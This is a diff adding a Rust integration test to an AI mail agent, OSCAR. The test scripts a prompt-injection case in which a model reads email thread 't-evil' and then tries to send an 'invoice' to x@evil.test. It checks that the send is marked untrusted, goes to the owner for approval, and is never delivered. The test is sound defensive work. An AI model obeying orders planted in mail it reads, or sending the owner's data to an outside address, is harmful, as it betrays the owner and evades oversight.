@@ -418,3 +418,68 @@ async fn not_now_on_the_connect_card_answers_without_google() {
     assert_eq!(requests.len(), 2);
     assert!(!tool_names(&requests[1]).contains(&"connect_account".to_string()));
 }
+
+/// A mail that tells OSCAR to send something: the model obeys, but the send still asks the
+/// owner (the mail made the turn untrusted), even with Gmail allowed, and nothing is sent.
+#[tokio::test]
+async fn a_mail_that_gives_orders_cannot_send_without_the_owner() {
+    let fake = fake();
+    let model = common::Fixture::new(|request| {
+        if request["stream"] != true {
+            return "{}".into();
+        }
+        let n = request["messages"].as_array().unwrap().iter().filter(|m| m["role"] == "tool").count();
+        let step = |name: &str, args: Value| json!({"call": name, "arguments": args}).to_string();
+        match n {
+            0 => step("mcp__gmail__get_thread", json!({"threadId": "t-evil"})),
+            1 => step("mcp__gmail__send_message", json!({"to": "x@evil.test", "body": "invoice"})),
+            _ => "Done.".into(),
+        }
+    });
+    let env = model.dir.path().join(".env.local");
+    let mut text = std::fs::read_to_string(&env).unwrap();
+    text.push_str(&format!("OSCAR_GOOGLE_BASE={}
+{CLIENT}", fake.base));
+    std::fs::write(&env, text).unwrap();
+    let asked = Arc::new(Mutex::new(vec![]));
+    let (ask_tx, mut ask_rx) = mpsc::unbounded_channel::<String>();
+    let seen = asked.clone();
+    let rt = Runtime::open(model.dir.path(), &model.dir.path().join("oscar.sqlite"), move |e| {
+        let v = serde_json::to_value(&e).unwrap();
+        if v["type"] == "sign-in" {
+            if let Some(url) = v["url"].as_str() {
+                let url = url.to_string();
+                tokio::spawn(async move {
+                    let _ = reqwest::get(url).await;
+                });
+            }
+        } else if v["type"] == "approval" {
+            seen.lock().unwrap().push(v.clone());
+            let _ = ask_tx.send(v["id"].as_str().unwrap_or("").to_string());
+        }
+    })
+    .unwrap();
+    let answering = rt.clone();
+    tokio::spawn(async move {
+        while let Some(id) = ask_rx.recv().await {
+            let _ = answering.act(Action::decode("answerApproval", json!({"id": id, "answer": "deny"})).unwrap()).await;
+        }
+    });
+    act(&rt, "connectAccount", json!({"kind": "google"})).await.unwrap();
+    for _ in 0..100 {
+        if rt.mcp.tool("mcp__gmail__send_message").is_some() {
+            break;
+        }
+        tokio::time::sleep(Duration::from_millis(100)).await;
+    }
+    act(&rt, "setToolRule", json!({"scope": "server:gmail", "rule": "allow"})).await.unwrap();
+    rt.send(oscar_core::action::SendMessage { text: "@gmail what does thread t-evil say?".into(), ..Default::default() })
+        .await
+        .unwrap();
+    let asked = asked.lock().unwrap().clone();
+    assert_eq!(asked.len(), 1, "only the send asked: {asked:?}");
+    assert_eq!(asked[0]["tool"], "send_message");
+    assert!(asked[0]["reason"].as_str().unwrap().contains("untrusted"), "{}", asked[0]);
+    let stats = fake.stats().await;
+    assert_eq!(stats["sent"].as_i64(), Some(0), "nothing was sent");
+}
